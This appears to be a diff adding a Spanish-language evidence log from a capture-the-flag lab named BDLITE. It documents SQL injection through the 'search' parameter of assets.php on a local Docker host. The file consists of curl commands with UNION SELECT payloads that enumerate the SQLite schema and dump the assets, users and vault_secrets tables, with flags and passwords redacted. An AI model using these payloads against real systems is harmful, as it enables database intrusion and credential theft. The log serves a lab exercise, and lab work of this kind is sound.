@@ -1,0 +1,24 @@
+BDLITE - Evidencia de inyeccion SQL (assets.php, parametro search)
+Fecha: 2026-12-02 22:32:34 UTC
+Sesion autenticada como admin (cookie omitida)
+
+== 1) Enumeracion de tablas ==
+$ curl -s --get --data-urlencode "search=' UNION SELECT 1,name,sql,4,5 FROM sqlite_master-- -" http://172.17.0.2/assets.php | grep -oE 'CREATE TABLE [^<]*'
+CREATE TABLE assets (id INTEGER PRIMARY KEY, asset_code TEXT, hostname TEXT, ip_addr TEXT, status TEXT)
+CREATE TABLE users (id INTEGER PRIMARY KEY, username TEXT, password TEXT, role TEXT)
+CREATE TABLE vault_secrets (id INTEGER PRIMARY KEY, secret_key TEXT, secret_value TEXT)
+
+== 2) Volcado de activos (incluye fila RESTRICTED) ==
+$ curl -s --get --data-urlencode "search=' UNION SELECT id,asset_code,hostname,ip_addr,status FROM assets-- -" http://172.17.0.2/assets.php | grep -oE 'FLAG-06|CISCO_BDLITE\{[^}]*\}'
+FLAG-06
+CISCO_BDLITE{REDACTADO}
+
+== 3) Volcado de usuarios (contrasenas en texto plano) ==
+$ curl -s --get --data-urlencode "search=' UNION SELECT id,username,password,role,5 FROM users-- -" http://172.17.0.2/assets.php | grep -oE '<td>[^<]*</td>' | sed 's/<[^>]*>//g' | paste - - - - - | grep -E 'admin|devuser'
+1	admin	REDACTADO	Administrator	5
+2	devuser	REDACTADO	Developer	5
+
+== 4) Volcado de vault_secrets (flag final) ==
+$ curl -s --get --data-urlencode "search=' UNION SELECT id,secret_key,secret_value,4,5 FROM vault_secrets-- -" http://172.17.0.2/assets.php | grep -oE 'FINAL_FLAG|CISCO_BDLITE\{[^}]*\}'
+FINAL_FLAG
+CISCO_BDLITE{REDACTADO}
